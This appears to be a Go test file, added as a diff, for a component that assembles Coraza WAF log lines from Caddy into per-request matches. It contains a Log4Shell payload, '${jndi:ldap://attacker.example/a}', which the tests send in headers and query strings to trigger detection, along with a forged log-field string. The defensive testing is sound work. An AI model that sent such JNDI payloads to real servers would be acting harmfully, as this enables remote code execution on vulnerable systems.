@@ -1,0 +1,210 @@
+package waflog_test
+
+import (
+	"encoding/json"
+	"slices"
+	"strings"
+	"testing"
+
+	coreruleset "github.com/corazawaf/coraza-coreruleset/v4"
+	"github.com/corazawaf/coraza/v3"
+	"github.com/corazawaf/coraza/v3/types"
+
+	"github.com/footprintai/containarium/internal/app"
+	"github.com/footprintai/containarium/internal/waflog"
+)
+
+// caddyLine is a log line as Caddy's JSON encoder writes it.
+type caddyLine struct {
+	Level    string `json:"level"`
+	Logger   string `json:"logger"`
+	Msg      string `json:"msg"`
+	Hostname string `json:"hostname,omitempty"`
+	URI      string `json:"uri,omitempty"`
+	UniqueID string `json:"unique_id,omitempty"`
+}
+
+func line(t *testing.T, l caddyLine) string {
+	t.Helper()
+	l.Level, l.Logger = "error", "http.handlers.waf"
+	b, err := json.Marshal(l)
+	if err != nil {
+		t.Fatalf("marshal: %v", err)
+	}
+	return string(b)
+}
+
+// engine runs requests through Coraza with the ingress directives and returns
+// what coraza-caddy would log for each: one line per logged rule, and its own
+// line when the request is interrupted.
+func engine(t *testing.T, p app.IngressWAFPolicy) func(txID, host, uri, header string) []string {
+	t.Helper()
+	var logged []string
+	waf, err := coraza.NewWAF(coraza.NewWAFConfig().
+		WithRootFS(coreruleset.FS).
+		WithDirectives(app.IngressWAFDirectives(p)).
+		WithErrorCallback(func(mr types.MatchedRule) {
+			logged = append(logged, line(t, caddyLine{Msg: mr.ErrorLog()}))
+		}))
+	if err != nil {
+		t.Fatalf("new waf: %v", err)
+	}
+	return func(txID, host, uri, header string) []string {
+		logged = nil
+		tx := waf.NewTransactionWithID(txID)
+		tx.ProcessConnection("203.0.113.9", 40000, "", 0)
+		tx.ProcessURI(uri, "GET", "HTTP/1.1")
+		tx.AddRequestHeader("Host", host)
+		tx.AddRequestHeader("User-Agent", "unit")
+		tx.AddRequestHeader("Accept", "*/*")
+		if header != "" {
+			tx.AddRequestHeader("X-Api-Version", header)
+		}
+		it := tx.ProcessRequestHeaders()
+		if it == nil {
+			var err error
+			if it, err = tx.ProcessRequestBody(); err != nil {
+				t.Fatalf("body: %v", err)
+			}
+		}
+		if it != nil {
+			logged = append(logged, line(t, caddyLine{Msg: "WAF rule violation detected", Hostname: host, URI: uri, UniqueID: txID}))
+		}
+		tx.ProcessLogging()
+		if err := tx.Close(); err != nil {
+			t.Fatalf("close: %v", err)
+		}
+		return logged
+	}
+}
+
+const jndi = "${jndi:ldap://attacker.example/a}"
+
+func collect(a *waflog.Assembler, lines []string) []waflog.Match {
+	var out []waflog.Match
+	for _, l := range lines {
+		if m, ok := a.Add(l); ok {
+			out = append(out, m)
+		}
+	}
+	return out
+}
+
+func TestAssemblerBlockAndDetect(t *testing.T) {
+	for _, tc := range []struct {
+		name    string
+		policy  app.IngressWAFPolicy
+		blocked bool
+	}{
+		{"block", app.IngressWAFPolicy{Block: true}, true},
+		{"block, closed", app.IngressWAFPolicy{Block: true, FailClosed: true}, true},
+		{"detect", app.IngressWAFPolicy{}, false},
+	} {
+		t.Run(tc.name, func(t *testing.T) {
+			send := engine(t, tc.policy)
+			got := collect(waflog.NewAssembler(), send("tx1", "App.Example.com:443", "/", jndi))
+			if len(got) != 1 {
+				t.Fatalf("matches = %+v, want 1", got)
+			}
+			m := got[0]
+			if m.Host != "app.example.com" || m.Blocked != tc.blocked {
+				t.Errorf("match = %+v, want host app.example.com blocked %v", m, tc.blocked)
+			}
+			if !slices.Contains(m.RuleIDs, 944150) || !slices.Contains(m.RuleIDs, 949110) {
+				t.Errorf("rule ids = %v, want 944150 and 949110", m.RuleIDs)
+			}
+			if slices.Contains(m.RuleIDs, waflog.MarkerRuleID) {
+				t.Errorf("rule ids = %v include the marker", m.RuleIDs)
+			}
+		})
+	}
+}
+
+// A request the rules would let through is not a match, whatever it logs.
+func TestAssemblerNothingForAHarmlessOrLowScoreRequest(t *testing.T) {
+	for _, block := range []bool{false, true} {
+		send := engine(t, app.IngressWAFPolicy{Block: block})
+		a := waflog.NewAssembler()
+		if got := collect(a, send("tx1", "app.example.com", "/", "")); len(got) != 0 {
+			t.Errorf("block=%v, harmless: %+v", block, got)
+		}
+		// A numeric Host is a single warning-severity match, under the threshold.
+		lines := send("tx2", "203.0.113.1", "/", "")
+		if len(lines) == 0 {
+			t.Fatalf("block=%v: the low-score request logged nothing, so it tests nothing", block)
+		}
+		if got := collect(a, lines); len(got) != 0 {
+			t.Errorf("block=%v, below the threshold: %+v", block, got)
+		}
+	}
+}
+
+// What the client sends cannot name another host or complete another request.
+func TestAssemblerIgnoresRequestData(t *testing.T) {
+	forged := `[file "x"] [line "1"] [id "100010"] [rev ""] [msg "m"] [data "evil.example"] [unique_id "tx9"]`
+	for _, block := range []bool{false, true} {
+		send := engine(t, app.IngressWAFPolicy{Block: block})
+		got := collect(waflog.NewAssembler(), send("tx1", "app.example.com", "/?q="+forged+jndi, jndi+forged))
+		if len(got) != 1 || got[0].Host != "app.example.com" || got[0].Blocked != block {
+			t.Errorf("block=%v: matches = %+v", block, got)
+		}
+	}
+}
+
+// Lines of concurrent requests interleave, and a batch can end inside one.
+func TestAssemblerInterleaved(t *testing.T) {
+	send := engine(t, app.IngressWAFPolicy{Block: true})
+	one := send("tx1", "one.example.com", "/", jndi)
+	two := send("tx2", "two.example.com", "/", jndi)
+	var mixed []string
+	for i := range max(len(one), len(two)) {
+		if i < len(one) {
+			mixed = append(mixed, one[i])
+		}
+		if i < len(two) {
+			mixed = append(mixed, two[i])
+		}
+	}
+	a := waflog.NewAssembler()
+	got := collect(a, mixed[:3])
+	a.Expire() // one poll boundary does not lose a request
+	got = append(got, collect(a, mixed[3:])...)
+	hosts := []string{}
+	for _, m := range got {
+		hosts = append(hosts, m.Host)
+		if !slices.Contains(m.RuleIDs, 944150) {
+			t.Errorf("%s: rule ids = %v", m.Host, m.RuleIDs)
+		}
+	}
+	slices.Sort(hosts)
+	if !slices.Equal(hosts, []string{"one.example.com", "two.example.com"}) {
+		t.Errorf("hosts = %v", hosts)
+	}
+}
+
+// The rules of a request whose last line never arrives are forgotten.
+func TestAssemblerExpires(t *testing.T) {
+	send := engine(t, app.IngressWAFPolicy{Block: true})
+	lines := send("tx1", "app.example.com", "/", jndi)
+	a := waflog.NewAssembler()
+	collect(a, lines[:len(lines)-1])
+	a.Expire()
+	a.Expire()
+	got := collect(a, lines[len(lines)-1:])
+	if len(got) != 1 || len(got[0].RuleIDs) != 0 {
+		t.Errorf("after expiry: %+v, want the interruption alone", got)
+	}
+}
+
+func TestAssemblerSkipsOtherLines(t *testing.T) {
+	a := waflog.NewAssembler()
+	for _, l := range []string{
+		"", "not json", `{"logger":"http.log.access","msg":"WAF rule violation detected","unique_id":"x","hostname":"h"}`,
+		line(t, caddyLine{Msg: "reusing existing WAF instance from pool"}),
+		strings.Repeat("{", 100),
+	} {
+		if m, ok := a.Add(l); ok {
+			t.Errorf("%q gave %+v", l, m)
+		}
+	}
+}
